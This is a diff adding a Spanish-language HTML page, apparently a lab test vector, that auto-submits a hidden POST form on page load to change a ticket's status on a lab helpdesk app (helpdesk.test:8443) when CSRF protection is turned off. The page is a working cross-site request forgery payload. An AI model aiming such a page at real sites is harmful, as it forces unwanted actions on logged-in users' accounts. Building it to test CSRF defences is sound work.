@@ -1,0 +1,38 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<title>CSRF V1 - Formulario POST de nivel superior</title>
+</head>
+<body>
+<h1>V1: Formulario POST de nivel superior (autoenviado)</h1>
+<p>
+  Vector clásico: un formulario HTML normal, de nivel superior (no en iframe),
+  con <code>method="post"</code> apuntando al endpoint legítimo de la app del
+  laboratorio. Se autoenvía al cargar la página mediante
+  <code>form.submit()</code>. Si el navegador adjunta la cookie de sesión del
+  usuario autenticado en <code>helpdesk.test:8443</code> y la política CSRF
+  del hito está desactivada (CT-06/CT-07 off), el estado del ticket cambia
+  sin que la víctima haya hecho nada en la app legítima.
+</p>
+<p id="info"></p>
+<form id="f" method="post" action="">
+  <input type="hidden" name="estado" id="campo-estado" value="">
+</form>
+<script>
+  (function () {
+    var qs = new URLSearchParams(window.location.search);
+    var id = (qs.get("id") || "2").replace(/[^0-9]/g, "") || "2";
+    var estadoRaw = qs.get("estado") || "cerrado";
+    var estado = (estadoRaw === "abierto") ? "abierto" : "cerrado";
+    var form = document.getElementById("f");
+    form.action = "https://helpdesk.test:8443/tickets/" + id + "/estado/";
+    document.getElementById("campo-estado").value = estado;
+    document.getElementById("info").textContent =
+      "Objetivo: ticket id=" + id + " -> estado=" + estado +
+      " en " + form.action;
+    form.submit();
+  })();
+</script>
+</body>
+</html>
